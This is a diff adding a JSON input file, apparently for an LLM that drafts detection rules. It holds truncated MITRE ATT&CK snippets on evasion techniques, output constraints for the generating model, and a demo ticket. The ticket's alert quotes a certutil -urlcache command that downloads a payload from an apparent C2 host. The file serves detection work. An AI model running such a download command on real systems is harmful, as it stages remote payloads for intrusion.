@@ -1,0 +1,130 @@
+{
+  "detection_context": {
+    "attack_techniques": [
+      "T1078"
+    ],
+    "attack_technique_names": {},
+    "attack_tactics": [],
+    "detection_strategies": [],
+    "analytics": [],
+    "required_log_sources": [],
+    "required_fields": [],
+    "observable_types": [],
+    "platforms": [],
+    "supporting_evidence_ids": [
+      "b430b7ef-04f1-583e-8e51-f2edeac620fc",
+      "cff3bff4-ea60-5b95-8812-bed151087fea",
+      "e48b86e7-c7b9-5027-beea-4f29c3fa4b0b",
+      "3ba27fda-e38c-5d18-8302-9c738d2de010",
+      "4b8cf8cd-f4e2-547d-a387-316364a0cc68",
+      "7f93a1e6-18a6-56a0-b20d-bec76e20c537"
+    ],
+    "attack_technique_support": {},
+    "attack_tactic_support": {},
+    "detection_strategy_support": {},
+    "analytic_support": {},
+    "log_source_support": {}
+  },
+  "evidence_items": [
+    {
+      "correlation_group_id": null,
+      "evidence_id": "b430b7ef-04f1-583e-8e51-f2edeac620fc",
+      "evidence_role": "reference_knowledge",
+      "evidence_type": "detection",
+      "multi_representation_possible": false,
+      "normalized_value": "Detection Strategy for Process Argument Spoofing on Windows",
+      "raw_value": "Detection Strategy for Process Argument Spoofing on Windows",
+      "context": "",
+      "representation_count": 1,
+      "source": "mitre_attack",
+      "source_family": "mitre_attack"
+    },
+    {
+      "correlation_group_id": null,
+      "evidence_id": "cff3bff4-ea60-5b95-8812-bed151087fea",
+      "evidence_role": "reference_knowledge",
+      "evidence_type": "attack_mapping",
+      "multi_representation_possible": false,
+      "normalized_value": "Process Argument Spoofing Adversaries may attempt to hide process command-line arguments by overwriting process memory. Process command-line arguments are stored in the process environment block (PEB), a data structure used by",
+      "raw_value": "Process Argument Spoofing Adversaries may attempt to hide process command-line arguments by overwriting process memory. Process command-line arguments are stored in the process environment block (PEB), a data structure used by",
+      "context": "",
+      "representation_count": 1,
+      "source": "mitre_attack",
+      "source_family": "mitre_attack"
+    },
+    {
+      "correlation_group_id": null,
+      "evidence_id": "e48b86e7-c7b9-5027-beea-4f29c3fa4b0b",
+      "evidence_role": "reference_knowledge",
+      "evidence_type": "attack_mapping",
+      "multi_representation_possible": false,
+      "normalized_value": "Overwrite Process Arguments Adversaries may modify a process's in-memory arguments to change its name in order to appear as a legitimate or benign process. On Linux, the operating system stores command-line arguments in the proc",
+      "raw_value": "Overwrite Process Arguments Adversaries may modify a process's in-memory arguments to change its name in order to appear as a legitimate or benign process. On Linux, the operating system stores command-line arguments in the proc",
+      "context": "",
+      "representation_count": 1,
+      "source": "mitre_attack",
+      "source_family": "mitre_attack"
+    },
+    {
+      "correlation_group_id": null,
+      "evidence_id": "3ba27fda-e38c-5d18-8302-9c738d2de010",
+      "evidence_role": "reference_knowledge",
+      "evidence_type": "attack_mapping",
+      "multi_representation_possible": false,
+      "normalized_value": "Break Process Trees An adversary may attempt to evade process tree-based analysis by modifying executed malware's parent process ID (PPID). If endpoint protection software leverages the \u201cparent-child\" relationship for de",
+      "raw_value": "Break Process Trees An adversary may attempt to evade process tree-based analysis by modifying executed malware's parent process ID (PPID). If endpoint protection software leverages the \u201cparent-child\" relationship for de",
+      "context": "",
+      "representation_count": 1,
+      "source": "mitre_attack",
+      "source_family": "mitre_attack"
+    },
+    {
+      "correlation_group_id": null,
+      "evidence_id": "4b8cf8cd-f4e2-547d-a387-316364a0cc68",
+      "evidence_role": "reference_knowledge",
+      "evidence_type": "attack_mapping",
+      "multi_representation_possible": false,
+      "normalized_value": "Windows Remote Management Adversaries may use [Valid Accounts](https://attack.mitre.org/techniques/T1078) to interact with remote systems using Windows Remote Management (WinRM). The adversary may then perform actions as the l",
+      "raw_value": "Windows Remote Management Adversaries may use [Valid Accounts](https://attack.mitre.org/techniques/T1078) to interact with remote systems using Windows Remote Management (WinRM). The adversary may then perform actions as the l",
+      "context": "",
+      "representation_count": 1,
+      "source": "mitre_attack",
+      "source_family": "mitre_attack"
+    },
+    {
+      "correlation_group_id": null,
+      "evidence_id": "7f93a1e6-18a6-56a0-b20d-bec76e20c537",
+      "evidence_role": "source_claim",
+      "evidence_type": "entity",
+      "multi_representation_possible": false,
+      "normalized_value": "certutil binary by utilizing the --gpu-launcher argument. Similarly, certutil can download executable files , bypassing typical download",
+      "raw_value": "certutil binary by utilizing the --gpu-launcher argument. Similarly, certutil can download executable files , bypassing typical download",
+      "context": "",
+      "representation_count": 1,
+      "source": "cti_realm",
+      "source_family": "cti_realm"
+    }
+  ],
+  "generation_constraints": [
+    "Cite ONLY evidence IDs that exist in 'evidence_items'.",
+    "Assert log sources supported by 'detection_context' or declared ticket context.",
+    "Do NOT invent new MITRE ATT&CK technique IDs not present in 'grounded_attacks' or 'detection_context'.",
+    "Do NOT treat 'source_context' observables (e.g. reporting URLs or blog domains) as malicious detection criteria.",
+    "Every selection condition must cite at least one valid evidence_id.",
+    "Filters are optional; if no evidence supports an exclusion filter, return an empty filters list.",
+    "Output must strictly adhere to the LLMDetectionSpecificationDraft JSON schema."
+  ],
+  "graph_context": [],
+  "grounded_attacks": [],
+  "grounded_entities": [],
+  "ticket": {
+    "ticket_id": "TICKET-DEMO-FINAL-001",
+    "title": "Adversary executes certutil.exe with -urlcache argument to download remote payload",
+    "description": "process_creation telemetry alert: Process certutil.exe was executed with arguments -urlcache -split -f https://c2.threat-intel.org/payload.bin on Windows endpoint host.",
+    "severity": "info",
+    "source": "browser_extension",
+    "security_indicators": [],
+    "source_context": [],
+    "attack_references": []
+  }
+}
